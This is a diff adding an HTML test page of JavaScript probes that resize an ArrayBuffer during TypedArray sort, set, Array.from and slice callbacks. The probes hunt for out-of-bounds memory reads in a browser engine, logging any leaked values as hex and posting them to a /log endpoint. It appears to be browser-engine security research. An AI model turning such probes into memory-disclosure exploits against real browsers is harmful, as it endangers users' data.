@@ -1,0 +1,235 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S22</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S22: RAB TypedArray TOCTOU ===");
+
+// === A: TypedArray.sort with RAB resize in comparator ===
+L("--- A: sort + RAB shrink ---");
+try{
+  var rab=new ArrayBuffer(200, {maxByteLength:400});
+  var ta=new Float64Array(rab); // 25 elements (200/8)
+  for(var i=0;i<ta.length;i++) ta[i]=ta.length-i; // fill descending
+
+  L("A: before sort len="+ta.length+" byteLen="+rab.byteLength);
+
+  var shrunk=false;
+  var callCount=0;
+  var oobValues=[];
+
+  ta.sort(function(a,b){
+    callCount++;
+    if(!shrunk && callCount>5){
+      shrunk=true;
+      try{
+        rab.resize(16); // shrink to 2 Float64 elements
+        L("A: shrunk to "+rab.byteLength+" at call "+callCount);
+      }catch(e){L("A: shrink err: "+e.message);}
+    }
+    // After shrink, sort might read OOB
+    if(shrunk && (a!==0 && !isNaN(a))){
+      oobValues.push(a);
+    }
+    return a-b;
+  });
+
+  L("A: after sort calls="+callCount+" oob="+oobValues.length);
+  L("A: ta.length="+ta.length+" rab.byteLength="+rab.byteLength);
+  for(var i=0;i<Math.min(oobValues.length,10);i++){
+    var buf=new ArrayBuffer(8);
+    new Float64Array(buf)[0]=oobValues[i];
+    var u32=new Uint32Array(buf);
+    L("A: oob["+i+"]="+oobValues[i]+" hex="+hex32(u32[1])+hex32(u32[0]));
+  }
+
+  // Read what's left in the TA
+  try{
+    L("A: ta[0]="+ta[0]+" ta[1]="+ta[1]);
+    // Try accessing past shrunk boundary
+    try{L("A: ta[2]="+ta[2]);}catch(e2){L("A: ta[2] err: "+e2.message);}
+  }catch(e){L("A: read err: "+e.message);}
+}catch(e){L("A: "+e.message);}
+
+// === B: TypedArray.set with Proxy source + RAB shrink ===
+L("--- B: set + Proxy + RAB shrink ---");
+try{
+  var rab2=new ArrayBuffer(200, {maxByteLength:400});
+  var dest=new Uint32Array(rab2); // 50 elements
+
+  // Fill dest with marker pattern
+  for(var i=0;i<dest.length;i++) dest[i]=0xDEAD0000+i;
+
+  var shrunk2=false;
+  var readCount=0;
+
+  // Source: array-like Proxy that shrinks RAB on first read
+  var src={length:50};
+  for(var i=0;i<50;i++) src[i]=0xBEEF0000+i;
+
+  var proxySrc=new Proxy(src, {
+    get:function(target, prop){
+      if(prop==="length") return 50;
+      var idx=parseInt(prop);
+      if(!isNaN(idx)){
+        readCount++;
+        if(!shrunk2 && readCount>5){
+          shrunk2=true;
+          try{
+            rab2.resize(16); // shrink to 4 Uint32 elements
+            L("B: shrunk at read "+readCount);
+          }catch(e){L("B: shrink err: "+e.message);}
+        }
+      }
+      return target[prop];
+    }
+  });
+
+  try{
+    dest.set(proxySrc, 0);
+    L("B: set OK! reads="+readCount);
+  }catch(e){L("B: set err: "+e.message);}
+
+  L("B: rab2.byteLength="+rab2.byteLength+" dest.length="+dest.length);
+  // Check what's in dest
+  try{
+    for(var i=0;i<Math.min(dest.length,8);i++){
+      L("B: dest["+i+"]="+hex32(dest[i]));
+    }
+  }catch(e){L("B: read err: "+e.message);}
+}catch(e){L("B: "+e.message);}
+
+// === C: Int32Array.sort + RAB shrink (integer version) ===
+L("--- C: Int32Array sort + shrink ---");
+try{
+  var rab3=new ArrayBuffer(400, {maxByteLength:800});
+  var ia=new Int32Array(rab3); // 100 elements
+  for(var i=0;i<ia.length;i++) ia[i]=ia.length-i;
+
+  var shrunk3=false;
+  var cc3=0;
+  var leaked=[];
+
+  ia.sort(function(a,b){
+    cc3++;
+    if(!shrunk3 && cc3>10){
+      shrunk3=true;
+      rab3.resize(8); // 2 Int32 elements
+      L("C: shrunk at call "+cc3);
+    }
+    if(shrunk3){
+      leaked.push({a:a,b:b,call:cc3});
+    }
+    return a-b;
+  });
+
+  L("C: calls="+cc3+" leaked="+leaked.length);
+  for(var i=0;i<Math.min(leaked.length,10);i++){
+    L("C: call"+leaked[i].call+": a="+hex32(leaked[i].a)+" b="+hex32(leaked[i].b));
+  }
+}catch(e){L("C: "+e.message);}
+
+// === D: Uint8Array.set from normal Array with valueOf TOCTOU ===
+L("--- D: valueOf TOCTOU ---");
+try{
+  var rab4=new ArrayBuffer(100, {maxByteLength:200});
+  var u8=new Uint8Array(rab4);
+  for(var i=0;i<u8.length;i++) u8[i]=0xAA;
+
+  var evil={
+    length:100,
+    0:{valueOf:function(){
+      rab4.resize(4);
+      L("D: shrunk in valueOf!");
+      return 0x42;
+    }}
+  };
+  for(var i=1;i<100;i++) evil[i]=0x55;
+
+  try{
+    u8.set(evil, 0);
+    L("D: set OK");
+  }catch(e){L("D: set err: "+e.message);}
+
+  L("D: rab4.byteLength="+rab4.byteLength);
+  try{
+    for(var i=0;i<Math.min(u8.length,8);i++){
+      L("D: u8["+i+"]="+("0"+u8[i].toString(16)).slice(-2));
+    }
+  }catch(e){L("D: read err: "+e.message);}
+}catch(e){L("D: "+e.message);}
+
+// === E: Array.from(TypedArray) with resize ===
+L("--- E: Array.from + RAB ---");
+try{
+  var rab5=new ArrayBuffer(80, {maxByteLength:160});
+  var f64=new Float64Array(rab5); // 10 elements
+  for(var i=0;i<f64.length;i++) f64[i]=i+0.5;
+
+  var shrunk5=false;
+  var result=Array.from(f64, function(val, idx){
+    if(!shrunk5 && idx>3){
+      shrunk5=true;
+      rab5.resize(8); // 1 Float64 element
+      L("E: shrunk at idx "+idx);
+    }
+    return val;
+  });
+
+  L("E: result.length="+result.length);
+  for(var i=0;i<result.length;i++){
+    if(result[i]!==undefined){
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=result[i];
+      var u32=new Uint32Array(buf);
+      L("E: ["+i+"]="+result[i]+" hex="+hex32(u32[1])+hex32(u32[0]));
+    }else{
+      L("E: ["+i+"]=undefined");
+    }
+  }
+}catch(e){L("E: "+e.message);}
+
+// === F: slice + constructor Species with RAB ===
+L("--- F: slice species ---");
+try{
+  var rab6=new ArrayBuffer(80, {maxByteLength:160});
+  var src6=new Float64Array(rab6);
+  for(var i=0;i<src6.length;i++) src6[i]=i*1.1;
+
+  // Override Symbol.species to get callback during slice
+  try{
+    var origSpecies=Float64Array[Symbol.species];
+    Object.defineProperty(src6.constructor, Symbol.species, {
+      get:function(){
+        L("F: species getter! shrinking...");
+        rab6.resize(8);
+        return Float64Array;
+      }
+    });
+    var sliced=src6.slice(0,10);
+    L("F: slice OK, len="+sliced.length);
+    for(var i=0;i<sliced.length;i++){
+      var buf=new ArrayBuffer(8);
+      new Float64Array(buf)[0]=sliced[i];
+      var u32=new Uint32Array(buf);
+      L("F: ["+i+"]="+sliced[i]+" hex="+hex32(u32[1])+hex32(u32[0]));
+    }
+  }catch(e){L("F: "+e.message);}
+}catch(e){L("F: "+e.message);}
+
+L("=== S22 DONE ===");
+}
+</script>
+</body>
+</html>
